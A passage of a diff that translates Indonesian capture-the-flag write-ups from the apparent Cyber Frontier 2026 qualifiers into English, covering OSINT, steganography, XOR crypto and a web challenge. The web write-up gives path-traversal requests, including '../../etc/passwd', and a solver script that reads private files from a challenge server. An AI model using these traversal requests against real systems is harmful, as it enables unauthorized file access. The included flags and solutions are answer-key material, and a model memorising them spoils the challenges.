+We inspect `review.txt` and the table relationship rules in `schema.txt`, then look up the initial booking entry for `BK-5819` in `bookings.csv`:
 
 ```bash
 $ cat review.txt
@@ -515,11 +515,11 @@ $ grep "BK-5819" bookings.csv
 BK-5819,2026-10-11T17:20:00Z,@gerbang_senja,GA
 ```
 
-Dari sini kita mendapatkan waktu mulai tur **`START_UTC = 2026-10-11T17:20:00Z`** (konversi dari `12 Oktober 2026 00.20 WIB` / UTC+7), rute **`GA`**, dan handle **`@gerbang_senja`**.
+From `review.txt` (noting the tour started October 12, 2026 at 00:20 WIB / UTC+7, on the Gerbang Atas `GA` route, with guide `@gerbang_senja`) and `bookings.csv`, we obtain the tour start time **`START_UTC = 2026-10-11T17:20:00Z`**, route **`GA`**, and handle **`@gerbang_senja`**.
 
-### Langkah 2: Cari `UID` dan `LISENSI_EFEKTIF` Pemandu Saat Tur Dimulai
+### Step 2: Find the Guide's `UID` and `LISENSI_EFEKTIF` at Tour Start Time
 
-Kita cari pemilik akun `@gerbang_senja` pada saat `2026-10-11T17:20:00Z` di `archive-alias.csv`, lalu lacak lisensi awalnya di `profile-export.csv` dan lisensi efektifnya di `license-changes.csv`:
+We look up the owner of `@gerbang_senja` at `2026-10-11T17:20:00Z` in `archive-alias.csv`, then trace their initial snapshot license in `profile-export.csv` and their effective license at tour time in `license-changes.csv`:
 
 ```bash
 $ grep "@gerbang_senja" archive-alias.csv
@@ -527,7 +527,7 @@ $ grep "@gerbang_senja" archive-alias.csv
 @gerbang_senja,G0884,2026-10-11T18:00:00Z,2027-01-01T00:00:00Z
 ```
 
-Karena `2026-10-11T17:20:00Z` berada di dalam interval `[2026-01-01T00:00:00Z, 2026-10-11T18:00:00Z)`, maka **`UID = G0721`** (akun baru berpindah ke `G0884` pukul `18:00:00Z`). Selanjutnya kita cek lisensi milik `G0721`:
+Because `2026-10-11T17:20:00Z` falls within `[2026-01-01T00:00:00Z, 2026-10-11T18:00:00Z)`, the active owner is **`UID = G0721`** (the handle only transferred to `G0884` at `18:00:00Z`). Next, we check the license belonging to `G0721`:
 
 ```bash
 $ grep "G0721" profile-export.csv
@@ -538,11 +538,11 @@ LIC-118,LIC-829,2026-10-11T17:00:00Z,2027-01-01T00:00:00Z
 LIC-118,LIC-118,2026-01-01T00:00:00Z,2026-10-11T17:00:00Z
 ```
 
-Pada pukul `17:20:00Z` (setelah `17:00:00Z`), lisensi `LIC-118` telah berubah menjadi **`LISENSI_EFEKTIF = LIC-829`**.
+At `17:20:00Z` (after `17:00:00Z`), license `LIC-118` had already transitioned to **`LISENSI_EFEKTIF = LIC-829`**.
 
-### Langkah 3: Lacak `Permit`, `Token`, `VISIT`, dan `TEAM` yang Sah
+### Step 3: Trace the Valid `Permit`, `Token`, `VISIT`, and `TEAM`
 
-Sesuai `schema.txt`, untuk `BK-5819` kita ambil revisi `confirmed` terakhir pada atau sebelum `2026-10-11T17:20:00Z` dari `booking-amendments.csv`:
+Per `schema.txt`, for `BK-5819` we take the latest `confirmed` amendment at or before `2026-10-11T17:20:00Z` from `booking-amendments.csv`:
 
 ```bash
 $ grep "BK-5819" booking-amendments.csv
@@ -551,9 +551,9 @@ BK-5819,2026-10-11T15:00:00Z,PR-81737105,confirmed
 BK-5819,2026-10-11T17:10:00Z,PR-60728327,confirmed
 ```
 
-Revisi pukul `18:10:00Z` tidak berlaku karena terjadi setelah waktu mulai tur (`17:20:00Z`). Maka versi `confirmed` terakhir sebelum `17:20:00Z` adalah versi pukul `17:10:00Z` dengan permit **`PR-60728327`**.
+The `18:10:00Z` amendment is invalid because it occurred after the tour start time (`17:20:00Z`). Thus, the latest `confirmed` version prior to `17:20:00Z` is the `17:10:00Z` revision with permit **`PR-60728327`**.
 
-Kita petakan `PR-60728327` ke `permit-index.csv` dan `visit-assignments.csv`:
+We map `PR-60728327` through `permit-index.csv` and `visit-assignments.csv`:
 
 ```bash
 $ grep "PR-60728327" permit-index.csv
@@ -564,18 +564,18 @@ AP-c4f24f228781,0741,2026-10-11T17:00:00Z,2027-01-01T00:00:00Z
 AP-c4f24f228781,7323,2026-01-01T00:00:00Z,2026-10-11T17:00:00Z
 ```
 
-Pada pukul `17:20:00Z`, nomor kunjungan efektif untuk token `AP-c4f24f228781` adalah **`VISIT = 0741`**. Sekarang kita cocokkan `LIC-829`, `2026-10-11T17:20:00Z`, rute `GA`, visit `0741`, dan status `completed` pada `basecamp-log.csv`:
+At `17:20:00Z`, the effective visit ID for token `AP-c4f24f228781` is **`VISIT = 0741`**. Now we match `LIC-829`, `2026-10-11T17:20:00Z`, route `GA`, visit `0741`, and status `completed` in `basecamp-log.csv`:
 
 ```bash
 $ grep "^LIC-829,2026-10-11T17:20:00Z,GA,.*,0741,completed" basecamp-log.csv
 LIC-829,2026-10-11T17:20:00Z,GA,TM-KRO,0741,completed
 ```
 
-Diperoleh **`TEAM = TM-KRO`**.
+This gives **`TEAM = TM-KRO`**.
 
-### Langkah 4: Susun String & Hitung Hash Flag
+### Step 4: Assemble the Canonical String & Compute the Flag Hash
 
-Kita gabungkan seluruh komponen dengan format `UID|LISENSI_EFEKTIF|TEAM|VISIT|START_UTC` (`G0721|LIC-829|TM-KRO|0741|2026-10-11T17:20:00Z`) dan ambil 24 karakter pertama SHA-256-nya:
+We concatenate all components in the format `UID|LISENSI_EFEKTIF|TEAM|VISIT|START_UTC` (`G0721|LIC-829|TM-KRO|0741|2026-10-11T17:20:00Z`) and take the first 24 hex characters of its SHA-256 digest:
 
 ```bash
 $ printf "G0721|LIC-829|TM-KRO|0741|2026-10-11T17:20:00Z" | sha256sum
@@ -592,26 +592,26 @@ CF2{osint_goa_kreo_74f570cc8952455187961ebf}
 
 ---
 title: "Kampung Pelangi"
-ctf: "Cyber Frontier 2026 - Penyisihan Online"
+ctf: "Cyber Frontier 2026 - Online Qualifiers"
 date: 2026-10-31
 category: osint
 difficulty: easy
 points: 150
-flag_format: "CF2{kampung_pelangi_<24 karakter pertama SHA256(jawaban UTF-8)>}"
-author: "Tim CF26-FDD02A8E7756"
+flag_format: "CF2{kampung_pelangi_<first 24 hex chars of SHA256(UTF-8 answer)>}"
+author: "Team CF26-FDD02A8E7756"
 ---
 
 # Kampung Pelangi
 
-## Ringkasan
+## Summary
 
-Berdasarkan `post.txt`, unggahan `@pelangi_utara` diterbitkan pada `2026-10-12 01:30 WIB`, yang setara dengan **`2026-10-11T18:30:00Z`** (UTC). Dengan menelusuri interval waktu aktif `[valid_from_utc, valid_until_utc)` pada `alias-history.csv`, `contact-history.csv`, dan `registry.csv` tepat pada `2026-10-11T18:30:00Z`, diperoleh **`UID-204`**, **`CONTACT-41`**, **`ENTITY-PELANGI-07`**, dan **`SLOT-014`**. String kanonis `UID-204|ENTITY-PELANGI-07|SLOT-014` menghasilkan 24 karakter pertama SHA-256 `74c32387760628b6ec0dcdfc`.
+According to `post.txt`, `@pelangi_utara` published a post at `2026-10-12 01:30 WIB`, which corresponds to **`2026-10-11T18:30:00Z`** (UTC). By tracing the active half-open intervals `[valid_from_utc, valid_until_utc)` across `alias-history.csv`, `contact-history.csv`, and `registry.csv` at `2026-10-11T18:30:00Z`, we obtain **`UID-204`**, **`CONTACT-41`**, **`ENTITY-PELANGI-07`**, and **`SLOT-014`**. The canonical string `UID-204|ENTITY-PELANGI-07|SLOT-014` produces a SHA-256 hash whose first 24 characters are `74c32387760628b6ec0dcdfc`.
 
-## Solusi
+## Solution
 
-### Langkah 1: Baca `post.txt` dan `rules.txt`
+### Step 1: Read `post.txt` and `rules.txt`
 
-Kita periksa waktu unggahan pada `post.txt` dan aturan evaluasi interval pada `rules.txt`:
+We inspect the publication timestamp in `post.txt` and the interval-evaluation rules in `rules.txt`:
 
 ```bash
 $ cat post.txt
@@ -629,11 +629,11 @@ Hash the UTF-8 bytes of that string, with no newline, and use the first
 24 lowercase hexadecimal SHA-256 characters in the flag.
 ```
 
-Waktu publikasi `2026-10-12 01:30 WIB` (UTC+7) bila dikonversi ke UTC adalah **`2026-10-11T18:30:00Z`**.
+Converting the publication timestamp `2026-10-12 01:30 WIB` (UTC+7) to UTC gives **`2026-10-11T18:30:00Z`**.
 
-### Langkah 2: Telusuri `UID`, `CONTACT`, `ENTITY`, dan `SLOT` pada `2026-10-11T18:30:00Z`
+### Step 2: Resolve `UID`, `CONTACT`, `ENTITY`, and `SLOT` at `2026-10-11T18:30:00Z`
 
-Kita tampilkan isi `alias-history.csv`, `contact-history.csv`, dan `registry.csv`:
+We inspect the contents of `alias-history.csv`, `contact-history.csv`, and `registry.csv`:
 
 ```bash
 $ cat alias-history.csv
@@ -659,19 +659,19 @@ CONTACT-22,ENTITY-PELANGI-02,SLOT-002,2026-01-01T00:00:00Z,,legacy
 CONTACT-55,ENTITY-PELANGI-55,SLOT-055,2026-10-11T20:00:00Z,,current
 ```
 
-Dari ketiga tabel di atas pada waktu **`2026-10-11T18:30:00Z`**:
-1. **`alias-history.csv`**: `@pelangi_utara` dimiliki oleh **`UID-204`** (`2026-10-11T18:00:00Z <= 18:30:00Z < 2026-10-11T20:00:00Z`).
-2. **`contact-history.csv`**: `UID-204` terhubung ke **`CONTACT-41`** (`2026-10-11T17:00:00Z <= 18:30:00Z < 2026-10-11T19:00:00Z`).
-3. **`registry.csv`**: `CONTACT-41` terdaftar pada **`ENTITY-PELANGI-07`** dan **`SLOT-014`** (`2026-10-11T18:00:00Z <= 18:30:00Z < 2026-10-11T19:00:00Z`).
+Evaluating all three tables at **`2026-10-11T18:30:00Z`**:
+1. **`alias-history.csv`**: `@pelangi_utara` was owned by **`UID-204`** (`2026-10-11T18:00:00Z <= 18:30:00Z < 2026-10-11T20:00:00Z`).
+2. **`contact-history.csv`**: `UID-204` was bound to **`CONTACT-41`** (`2026-10-11T17:00:00Z <= 18:30:00Z < 2026-10-11T19:00:00Z`).
+3. **`registry.csv`**: `CONTACT-41` was registered to **`ENTITY-PELANGI-07`** and **`SLOT-014`** (`2026-10-11T18:00:00Z <= 18:30:00Z < 2026-10-11T19:00:00Z`).
 
-Maka jawaban kanonisnya adalah:
+Thus, the canonical answer is:
 ```text
 UID-204|ENTITY-PELANGI-07|SLOT-014
 ```
 
-### Langkah 3: Hitung Hash SHA-256 Flag
+### Step 3: Compute the SHA-256 Flag Hash
 
-Kita hitung SHA-256 dari string `UID-204|ENTITY-PELANGI-07|SLOT-014` tanpa newline:
+We compute the SHA-256 digest of `UID-204|ENTITY-PELANGI-07|SLOT-014` with no trailing newline:
 
 ```bash
 $ printf "UID-204|ENTITY-PELANGI-07|SLOT-014" | sha256sum
@@ -688,43 +688,43 @@ CF2{kampung_pelangi_74c32387760628b6ec0dcdfc}
 
 ---
 title: "Kota Lama"
-ctf: "Cyber Frontier 2026 - Penyisihan Online"
+ctf: "Cyber Frontier 2026 - Online Qualifiers"
 date: 2026-10-31
 category: forensics
 difficulty: medium
 points: 100
 flag_format: "CF2{kota_lama_...}"
-author: "Tim CF26-FDD02A8E7756"
+author: "Team CF26-FDD02A8E7756"
 ---
 
 # Kota Lama
 
-## Ringkasan
+## Summary
 
-Tiga berkas gambar diambil dari satu arsip. Rantai penguasaan (`chain-of-custody.csv`) menunjukkan mana yang benar-benar salinan kamera asli; dua berkas lainnya adalah turunan atau scan independen yang membawa pesan LSB pengecoh.
+Three image files were extracted from an archive. The chain of custody (`chain-of-custody.csv`) reveals which file is the genuine original camera capture; the other two files are either a derived copy or an independent scan carrying decoy LSB messages.
 
-## Solusi
+## Solution
 
-### Langkah 1: Ikuti rantai penguasaan
+### Step 1: Follow the Chain of Custody
 
-`chain-of-custody.csv` mencatat tiga operasi: `camera_ingest` menghasilkan **capture-101.png** (hash input kosong karena ia sumbernya sendiri -- ini yang asli), `resize_and_reencode` menghasilkan **capture-102.png** dengan `input_sha256` yang cocok dengan hash capture-101 (jadi ia turunan sah, bukan asli), dan `independent_scan` menghasilkan **capture-103.png** tanpa `input_sha256` sama sekali (bukan turunan dari capture-101 -- scan terpisah, kemungkinan pengecoh).
+`chain-of-custody.csv` records three operations: `camera_ingest` produced **capture-101.png** (empty input hash because it is its own source — this is the original), `resize_and_reencode` produced **capture-102.png** with an `input_sha256` matching `capture-101`'s hash (making it a legitimate derivative, not the original), and `independent_scan` produced **capture-103.png** with no `input_sha256` at all (not derived from `capture-101` — a separate scan, likely a decoy).
 
-### Langkah 2: Ekstraksi LSB hanya pada capture-101.png
+### Step 2: Extract LSB Only from capture-101.png
 
-Baca bit paling rendah tiap kanal R, G, B berurutan kiri ke kanan, atas ke bawah, MSB per byte lebih dahulu, berhenti pada byte NUL pertama. capture-101 menghasilkan `KL-ORIGINAL-7F2A`, sedangkan capture-102 dan capture-103 masing-masing menghasilkan `KL-PREVIEW-DECOY` dan `KL-SCAN-NO-RECORD` -- mengonfirmasi keduanya adalah pengecoh.
+Read the least significant bit of each R, G, B channel sequentially from left to right, top to bottom, MSB-first per byte, stopping at the first NUL byte. `capture-101` yields `KL-ORIGINAL-7F2A`, whereas `capture-102` and `capture-103` yield `KL-PREVIEW-DECOY` and `KL-SCAN-NO-RECORD` respectively — confirming both are decoys.
 
-Jalankan dari folder `writeup/` (lampiran ada di `attachments/`):
+Run from the `writeup/` directory (with the attachments inside `attachments/`):
 
 ```bash
 python3 -I solve-kota-lama.py
 ```
 
-Skrip lengkap:
+Full script:
 
 ```python
-"""Solver untuk Kota Lama (Digital Forensics, CF2026). Membutuhkan exiftool
-untuk membandingkan metadata (tanda tangan rantai penguasaan) dan Pillow
-untuk membaca piksel PNG."""
+"""Solver for Kota Lama (Digital Forensics, CF2026). Requires exiftool
+to compare metadata (chain-of-custody signatures) and Pillow
+to read PNG pixels."""
 import hashlib
 import io
 import os
@@ -739,8 +739,8 @@ ZIP = sys.argv[1] if len(sys.argv) > 1 else "attachments/kota-lama-lampiran.zip"
 
 
 def lsb_message(png_bytes):
-    """Baca bit paling rendah kanal R,G,B berurutan kiri->kanan, atas->bawah,
-    MSB per byte lebih dahulu. Berhenti pada byte NUL pertama."""
+    """Read the least significant bit of R,G,B channels sequentially left->right,
+    top->bottom, MSB-first per byte. Stop at the first NUL byte."""
     im = Image.open(io.BytesIO(png_bytes)).convert("RGB")
     w, h = im.size
     px = im.load()
@@ -764,10 +764,10 @@ with zipfile.ZipFile(ZIP) as z:
         if name.startswith("capture-") and name.endswith(".png")
     }
 
-# 1. Rantai penguasaan: capture-101 adalah ingest kamera asli. capture-102 adalah
-#    preview hasil resize+reencode dengan input_sha256 yang cocok dengan hash
-#    capture-101 -- turunan sah. capture-103 (independent_scan) tidak punya
-#    input_sha256 -- bukan turunan dari capture-101, jadi bukan salinan asli.
+# 1. Chain of custody: capture-101 is the original camera ingest. capture-102 is a
+#    resized+reencoded preview whose input_sha256 matches capture-101's hash
+#    -- legitimate derivative. capture-103 (independent_scan) has no
+#    input_sha256 -- not derived from capture-101, so not an original copy.
 print("--- chain-of-custody.csv ---")
 print(custody)
 
@@ -783,7 +783,7 @@ original_hash = hashlib.sha256(captures["capture-101.png"]).hexdigest()
 assert f"camera_ingest,{original_hash}," in custody.replace(" ", "")
 print("capture-101.png dikonfirmasi sebagai ORIGINAL (camera_ingest).")
 
-# 2. Ekstraksi LSB dari berkas asli saja.
+# 2. Extract LSB from the original file only.
 pesan = lsb_message(captures["capture-101.png"])
 print("pesan (capture-101, asli):", pesan)
 print("pesan (capture-102, turunan/decoy):", lsb_message(captures["capture-102.png"]))
@@ -793,7 +793,7 @@ flag = "CF2{kota_lama_" + hashlib.sha256(pesan).hexdigest()[:24] + "}"
 print("flag:", flag)
 ```
 
-Hasil:
+Output:
 
 ```
 capture-101.png dikonfirmasi sebagai ORIGINAL (camera_ingest).
@@ -813,26 +813,26 @@ CF2{kota_lama_0b4f827d6420e7b43df1fa64}
 
 ---
 title: "Kucingan"
-ctf: "Cyber Frontier 2026 - Penyisihan Online"
+ctf: "Cyber Frontier 2026 - Online Qualifiers"
 date: 2026-10-31
 category: osint
 difficulty: easy
 points: 125
-flag_format: "CF2{osint_kucingan_<24 karakter pertama SHA256(teks tersebut)>}"
-author: "Tim CF26-FDD02A8E7756"
+flag_format: "CF2{osint_kucingan_<first 24 hex chars of SHA256(text)>}"
+author: "Team CF26-FDD02A8E7756"
 ---
 
 # Kucingan
 
-## Ringkasan
+## Summary
 
-Dari metadata EXIF pada `gerobak.jpg`, foto diambil pada **`2026-10-12`** (`Modify Date: 2026:10:12 00:05:00` WIB) di koordinat **`(-6.9675, 110.4169444)`**. Pada `gerai.csv`, gerai `K040` yang berada persis di titik tersebut sudah tidak aktif (`until_date_exclusive = 2026-10-11`). Gerai aktif (`2026-10-01 <= 2026-10-12 < 2026-11-01`) dengan jarak terdekat dari titik foto adalah **`K011`** (`-6.9674600, 110.4169844`, selisih hanya `0.00004` derajat atau ~6,2 meter) dengan operator **`A11`**. String `K011|A11|2026-10-12` menghasilkan 24 karakter pertama SHA-256 `304acad5fac477f4232a955e`.
+From the EXIF metadata in `gerobak.jpg`, the photo was taken on **`2026-10-12`** (`Modify Date: 2026:10:12 00:05:00` WIB) at coordinates **`(-6.9675, 110.4169444)`**. In `gerai.csv`, stall `K040`, which sits at that exact spot, is no longer active (`until_date_exclusive = 2026-10-11`). The active stall (`2026-10-01 <= 2026-10-12 < 2026-11-01`) closest to the photo location is **`K011`** (`-6.9674600, 110.4169844`, differing by only `0.00004` degrees or ~6.2 meters) operated by **`A11`**. The string `K011|A11|2026-10-12` yields a SHA-256 hash whose first 24 characters are `304acad5fac477f4232a955e`.
 
-## Solusi
+## Solution
 
-### Langkah 1: Baca `kebijakan.txt` dan Ekstrak EXIF `gerobak.jpg`
+### Step 1: Read `kebijakan.txt` and Extract EXIF Data from `gerobak.jpg`
 
-Kita periksa aturan di `kebijakan.txt` dan baca tanggal serta koordinat GPS desimal pada `gerobak.jpg` menggunakan `exiftool`:
+We check the policy rules in `kebijakan.txt` (requiring WGS84 coordinates, an active stall on the photo date over `[from_date, until_date_exclusive)`, and the closest geodesic distance) and extract the decimal timestamp and GPS coordinates from `gerobak.jpg` using `exiftool`:
 
 ```bash
 $ cat kebijakan.txt
@@ -844,13 +844,13 @@ GPS Latitude                    : -6.9675
 GPS Longitude                   : 110.416944444444
 ```
 
-Dari metadata EXIF diperoleh:
-- Tanggal foto (WIB): **`2026-10-12`**
-- Koordinat foto: **`(-6.9675000, 110.4169444)`**
+From the EXIF metadata we obtain:
+- Photo date (WIB): **`2026-10-12`**
+- Photo coordinates: **`(-6.9675000, 110.4169444)`**
 
-### Langkah 2: Cari Gerai Aktif Terdekat di `gerai.csv`
+### Step 2: Locate the Nearest Active Stall in `gerai.csv`
 
-Kita filter baris pada `gerai.csv` yang berada di sekitar lintang `-6.967`:
+We filter rows in `gerai.csv` near latitude `-6.967`:
 
 ```bash
 $ grep ",-6\.967" gerai.csv
@@ -861,21 +861,21 @@ K028,-6.9677000,110.4166000,2026-09-28,2026-10-25,A28
 K040,-6.9675000,110.4169444,2026-10-01,2026-10-11,A40
 ```
 
-Kita periksa masa berlaku `[from_date, until_date_exclusive)` pada tanggal **`2026-10-12`** dan jaraknya ke `(-6.9675000, 110.4169444)`:
-- `K040` (`-6.9675000, 110.4169444`): **Tidak aktif** karena `until_date_exclusive` adalah `2026-10-11`.
-- `K025` (`-6.9670000, 110.4160000`): **Tidak aktif** karena `until_date_exclusive` adalah `2026-10-11`.
-- **`K011`** (`-6.9674600, 110.4169844`): **Aktif** (`2026-10-01` s/d `2026-11-01`), operator **`A11`**, dengan selisih koordinat paling dekat ($\Delta\text{lat} = 0.00004^\circ$, $\Delta\text{lon} = 0.00004^\circ \approx 6{,}2\text{ m}$).
-- `K027` (`-6.9673500, 110.4170944`): Aktif, namun lebih jauh ($\Delta\text{lat} = 0.00015^\circ$, $\Delta\text{lon} = 0.00015^\circ \approx 23{,}5\text{ m}$).
-- `K028` (`-6.9677000, 110.4166000`): Aktif, namun lebih jauh ($\Delta\text{lat} = -0.00020^\circ$, $\Delta\text{lon} = -0.00034^\circ \approx 44{,}2\text{ m}$).
+Checking the validity window `[from_date, until_date_exclusive)` on **`2026-10-12`** and distance to `(-6.9675000, 110.4169444)`:
+- `K040` (`-6.9675000, 110.4169444`): **Inactive** because `until_date_exclusive` is `2026-10-11`.
+- `K025` (`-6.9670000, 110.4160000`): **Inactive** because `until_date_exclusive` is `2026-10-11`.
+- **`K011`** (`-6.9674600, 110.4169844`): **Active** (`2026-10-01` through `2026-11-01`), operator **`A11`**, with the smallest coordinate delta ($\Delta\text{lat} = 0.00004^\circ$, $\Delta\text{lon} = 0.00004^\circ \approx 6.2\text{ m}$).
+- `K027` (`-6.9673500, 110.4170944`): Active, but farther away ($\Delta\text{lat} = 0.00015^\circ$, $\Delta\text{lon} = 0.00015^\circ \approx 23.5\text{ m}$).
+- `K028` (`-6.9677000, 110.4166000`): Active, but farther away ($\Delta\text{lat} = -0.00020^\circ$, $\Delta\text{lon} = -0.00034^\circ \approx 44.2\text{ m}$).
 
-Dengan demikian, jawaban kanonis dengan format `ID_GERAI|OPERATOR|YYYY-MM-DD` adalah:
+Therefore, the canonical answer in `ID_GERAI|OPERATOR|YYYY-MM-DD` format is:
 ```text
 K011|A11|2026-10-12
 ```
 
-### Langkah 3: Hitung Hash SHA-256 Flag
+### Step 3: Compute the SHA-256 Flag Hash
 
-Kita hitung SHA-256 dari string `K011|A11|2026-10-12` tanpa newline:
+We compute the SHA-256 hash of `K011|A11|2026-10-12` without a trailing newline:
 
 ```bash
 $ printf "K011|A11|2026-10-12" | sha256sum
@@ -892,40 +892,40 @@ CF2{osint_kucingan_304acad5fac477f4232a955e}
 
 ---
 title: "Lawang Sewu"
-ctf: "Cyber Frontier 2026 - Penyisihan Online"
+ctf: "Cyber Frontier 2026 - Online Qualifiers"
 date: 2026-10-31
 category: web
 difficulty: easy
 points: 100
-flag_format: "CF2{web_lawang_sewu_...} (dikembalikan langsung oleh layanan)"
-author: "Tim CF26-FDD02A8E7756"
+flag_format: "CF2{web_lawang_sewu_...} (returned directly by the service)"
+author: "Team CF26-FDD02A8E7756"
 ---
 
 # Lawang Sewu
 
-## Deskripsi Soal
+## Challenge Description
 
-> Portal arsip menampilkan dokumen lewat parameter `page`. Periksa bagaimana aplikasi memuat berkas konfigurasi dan temukan dokumen bukti yang tersimpan di direktori non-publik.
+> The archive portal displays documents via the `page` parameter. Inspect how the application loads its configuration file and locate the proof document stored in a non-public directory.
 >
-> Akses soal: `http://103.196.155.224:8101`  
-> Format jawaban: flag lengkap `CF2{...}`. Target pengujian hanya layanan soal ini.
+> Challenge URL: `http://103.196.155.224:8101`  
+> Answer format: full flag `CF2{...}`. Testing is permitted only against this challenge service.
 
 ---
 
-## Ringkasan Alur Penyelesaian
+## Solution Overview
 
-1. **Inspeksi Tautan & Path Traversal Satu Level (`/arsip?page=../config.ini`):** Halaman utama portal arsip memuat daftar dokumen publik (`/arsip?page=sejarah.txt`, dll.) serta tautan menuju `/arsip?page=../config.ini`. Pengujian menunjukkan bahwa server memblokir traversal bertingkat (`../../`), namun mengizinkan traversal satu level (`../`) keluar dari folder `public/`.
-2. **Pembacaan Berkas Privat (`/arsip?page=../private/receipt.txt`):** Isi berkas `config.ini` mengungkap bahwa dokumen internal bernama `receipt.txt` disimpan pada direktori sejajar bernama `private`. Dengan mengakses `page=../private/receipt.txt` (tetap menggunakan satu level `../`), server mengembalikan flag secara langsung.
+1. **Link Inspection & Single-Level Path Traversal (`/arsip?page=../config.ini`):** The archive portal's main page lists public documents (`/arsip?page=sejarah.txt`, etc.) along with a link pointing to `/arsip?page=../config.ini`. Testing reveals that the server blocks multi-level traversal (`../../`), but permits single-level traversal (`../`) out of the `public/` directory.
+2. **Reading the Private File (`/arsip?page=../private/receipt.txt`):** `config.ini` discloses that an internal proof document named `receipt.txt` is stored in a sibling directory called `private`. Requesting `page=../private/receipt.txt` (still using only one `../` level) returns the flag directly.
 
 ---
 
-## Pembahasan Langkah demi Langkah
+## Step-by-Step Walkthrough
 
-### Langkah 1: Membaca `config.ini` via Traversal Satu Level
+### Step 1: Reading `config.ini` via Single-Level Traversal
 
-Saat membuka `http://103.196.155.224:8101`, halaman menampilkan tautan pembacaan dokumen melalui endpoint `/arsip?page=`. Salah satu tautan yang tersedia di halaman utama mengarah ke `page=../config.ini`.
+Opening `http://103.196.155.224:8101` presents document links served through `/arsip?page=`. One of the links directly visible on the main page points to `page=../config.ini`.
 
-Ketika kami mencoba melakukan path traversal lebih dalam seperti `page=../../etc/passwd`, server menolak request tersebut karena membatasi jumlah segmen `..`. Namun, karena `../config.ini` hanya naik satu level dari direktori dokumen publik (`public/`), request tersebut diizinkan dan menampilkan konfigurasi internal aplikasi:
+When we attempt deeper path traversal such as `page=../../etc/passwd`, the server rejects the request because it limits the number of `..` segments. However, since `../config.ini` only climbs one directory level above the public document root (`public/`), the request succeeds and reveals the application's internal configuration:
 
 ```ini
 [arsip]
@@ -934,29 +934,29 @@ direktori_pribadi = private
 berkas_bukti = receipt.txt
 ```
 
-### Langkah 2: Mengakses `../private/receipt.txt`
+### Step 2: Accessing `../private/receipt.txt`
 
-Dari `config.ini`, kita mengetahui struktur direktori di sisi server:
-- Dokumen reguler dibaca dari `public/<page>`
-- Direktori `private/` berada sejajar (sibling) dengan `public/`
-- Berkas target bernama `receipt.txt` di dalam `private/`
+From `config.ini`, we learn the server-side directory layout:
+- Regular documents are served from `public/<page>`
+- The `private/` directory sits as a sibling alongside `public/`
+- The target proof file is named `receipt.txt` inside `private/`
 
-Karena berpindah dari `public/` ke `private/receipt.txt` hanya membutuhkan satu kali naik direktori (`../private/receipt.txt`), filter anti-traversal tidak memblokir request tersebut.
+Because traversing from `public/` to `private/receipt.txt` only requires climbing one level (`../private/receipt.txt`), the anti-traversal filter allows the request through.
 
-![Langkah 1 & 2 - Pembacaan config.ini dan Ekstraksi Flag Lawang Sewu](screenshots/lawang_sewu_step1_terminal_solver.png)
+![Steps 1 & 2 - Reading config.ini and Extracting the Lawang Sewu Flag](screenshots/lawang_sewu_step1_terminal_solver.png)
 
 ---
 
-## Skrip Solver Otomatis (`solve-lawang-sewu.py`)
+## Automated Solver Script (`solve-lawang-sewu.py`)
 
 ```bash
 python3 -I solve-lawang-sewu.py
 ```
 
 ```python
-"""Solver untuk Lawang Sewu (Web Security, CF2026).
-Target: http://103.196.155.224:8101 (layanan soal resmi; satu-satunya target yang sah).
-Hanya memakai pustaka standar."""
+"""Solver for Lawang Sewu (Web Security, CF2026).
+Target: http://103.196.155.224:8101 (official challenge service; sole authorized target).
+Uses standard library only."""
 import sys
 import urllib.parse
 import urllib.request
@@ -969,21 +969,21 @@ def get(page):
     return urllib.request.urlopen(f"{BASE}/arsip?{q}", timeout=10).read().decode()
 
 
-# 1. Path traversal: halaman utama sudah menyebutkan "../config.ini" sebagai
-#    dokumen "Konfigurasi arsip" -- satu level traversal diterima, dua level
-#    ("../../...") ditolak server.
+# 1. Path traversal: the main page already references "../config.ini" as the
+#    "Konfigurasi arsip" document -- one traversal level is accepted, while two levels
+#    ("../../...") are rejected by the server.
 config = get("../config.ini")
 print("--- config.ini ---")
 print(config)
 
-# 2. config.ini membocorkan nama berkas internal (receipt.txt) di direktori
-#    "private" yang sejajar dengan direktori publik tempat page=sejarah.txt dkk
-#    berada. Lintasi satu level yang sama ke direktori private tersebut.
+# 2. config.ini leaks the internal filename (receipt.txt) in the "private"
+#    directory, which is a sibling of the public directory containing page=sejarah.txt
+#    etc. Traverse the same single level into that private directory.
 flag = get("../private/receipt.txt").strip()
 print("flag:", flag)
 ```
 
-Output eksekusi:
+Execution output:
 
 ```text
 --- config.ini ---
@@ -1005,26 +1005,25 @@ CF2{web_lawang_sewu_e4710b37cd0f26958ead}
 
 ---
 title: "Lumpia"
-ctf: "Cyber Frontier 2026 - Penyisihan Online"
+ctf: "Cyber Frontier 2026 - Online Qualifiers"
 date: 2026-10-31
 category: cryptography
 difficulty: easy
 points: 250
 flag_format: "CF2{crypto_lumpia_...}"
-author: "Tim CF26-FDD02A8E7756"
+author: "Team CF26-FDD02A8E7756"
 ---
-
 # Lumpia
 
-## Ringkasan
+## Summary
 
-Setiap rekaman transaksi pada `transactions.json` dienkripsi menggunakan operasi XOR berulang dengan mask tetap sepanjang 16 byte dan offset yang selalu direset ke nol pada awal tiap transaksi (`release-note.txt`). Karena 16 byte pertama plaintext transaksi `L-001` bocor melalui potongan spool printer (`LUMPIA-ORDER-V3:` pada `spool-recovery.json`), kita dapat langsung meng-XOR 16 byte pertama ciphertext `L-001` dengan string `LUMPIA-ORDER-V3:` untuk mendapatkan mask 16 byte secara utuh, lalu menggunakannya untuk mendekripsi muatan transaksi `L-002`.
+Every transaction record in `transactions.json` is encrypted using a repeating XOR operation with a fixed 16-byte mask whose offset is always reset to zero at the start of each transaction (`release-note.txt`). Because the first 16 bytes of plaintext for transaction `L-001` leaked through a printer spool fragment (`LUMPIA-ORDER-V3:` in `spool-recovery.json`), we can directly XOR the first 16 bytes of `L-001`'s ciphertext with the string `LUMPIA-ORDER-V3:` to recover the full 16-byte mask, then use it to decrypt transaction `L-002`'s payload.
 
-## Solusi
+## Solution
 
-### Langkah 1: Baca Catatan Implementasi & Data Transaksi
+### Step 1: Inspect Implementation Notes & Transaction Data
 
-Kita periksa isi ketiga berkas yang ada di dalam arsip lampiran (`release-note.txt`, `spool-recovery.json`, dan `transactions.json`):
+We examine the contents of the three files inside the attachment archive (`release-note.txt`, `spool-recovery.json`, and `transactions.json`):
 
 ```bash
 $ cat release-note.txt
@@ -1054,20 +1053,20 @@ $ cat transactions.json
 ]
 ```
 
-Dari ketiga berkas tersebut terlihat jelas:
